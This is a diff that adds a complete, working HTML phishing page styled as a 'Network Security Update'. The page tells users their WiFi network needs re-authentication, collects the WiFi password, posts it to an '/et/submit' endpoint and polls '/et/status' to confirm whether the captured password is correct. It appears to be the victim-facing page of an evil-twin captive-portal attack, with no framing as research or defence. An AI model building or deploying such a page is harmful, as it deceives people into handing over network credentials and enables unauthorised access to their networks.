@@ -1,0 +1,54 @@
+<!DOCTYPE html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Network Re-authentication</title>
+<style>
+*{box-sizing:border-box}
+body{margin:0;font-family:-apple-system,Segoe UI,Roboto,sans-serif;background:#f2f2f7;color:#1c1c1e;display:flex;min-height:100vh;align-items:center;justify-content:center;padding:16px}
+.card{background:#fff;border-radius:16px;padding:24px;max-width:360px;width:100%;box-shadow:0 8px 30px rgba(0,0,0,.08);text-align:center}
+.lock{font-size:44px;margin-bottom:8px}
+h1{font-size:20px;margin:0 0 10px}
+p{font-size:14px;color:#3a3a3c;line-height:1.5;margin:0 0 18px}
+input{width:100%;padding:14px;border:1px solid #c7c7cc;border-radius:10px;font-size:16px;margin-bottom:12px}
+button{width:100%;padding:14px;border:none;border-radius:10px;background:#007aff;color:#fff;font-size:16px;font-weight:600}
+button:disabled{opacity:.5}
+.msg{font-size:13px;margin-top:12px;min-height:18px}
+.err{color:#d32f2f}.ok{color:#2e7d32}
+.hide{display:none}
+</style></head><body>
+<div class="card">
+  <div class="lock">&#128274;</div>
+  <h1>Network Security Update</h1>
+  <p>WiFi network <b id="ssid">...</b> requires re-authentication to restore internet access. Please re-enter the network password.</p>
+  <form id="f">
+    <input id="pw" type="password" placeholder="WiFi Password" autocomplete="off" autocapitalize="off" spellcheck="false">
+    <button id="btn" type="submit">Connect</button>
+  </form>
+  <div id="msg" class="msg"></div>
+  <div id="done" class="msg ok hide">&#9989; Verified! You can close this page.</div>
+</div>
+<script>
+function $(id){return document.getElementById(id)}
+async function loadStatus(){
+  try{ var r=await fetch('/et/status'); var j=await r.json(); if(j.ssid) $('ssid').textContent=j.ssid; }catch(e){}
+}
+loadStatus();
+$('f').addEventListener('submit', async function(e){
+  e.preventDefault();
+  var pw=$('pw').value; if(!pw){$('msg').className='msg err';$('msg').textContent='Please enter the password';return}
+  $('btn').disabled=true; $('msg').className='msg'; $('msg').textContent='Verifying...';
+  try{
+    var r=await fetch('/et/submit',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({password:pw})});
+    if(!r.ok){ var t=await r.text(); $('msg').textContent='Server busy: '+t; $('btn').disabled=false; return; }
+  }catch(e){ $('msg').textContent='Error: '+e; $('btn').disabled=false; return; }
+  var tries=0;
+  var iv=setInterval(async function(){
+    tries++;
+    try{
+      var g=await fetch('/et/status'); var j=await g.json();
+      if(j.state===2){ clearInterval(iv); $('f').classList.add('hide'); $('done').classList.remove('hide'); $('msg').textContent=''; }
+      else if(j.state===3){ clearInterval(iv); $('msg').className='msg err'; $('msg').textContent='Incorrect password. Please try again.'; $('btn').disabled=false; $('pw').value=''; }
+      else if(j.state===4){ clearInterval(iv); $('msg').className='msg err'; $('msg').textContent=(j.msg||'Unable to reach network')+'. Try again.'; $('btn').disabled=false; }
+      else if(tries>40){ clearInterval(iv); $('msg').textContent='Timed out. Try again.'; $('btn').disabled=false; }
+    }catch(e){}
+  },500);
+});
+</script></body></html>
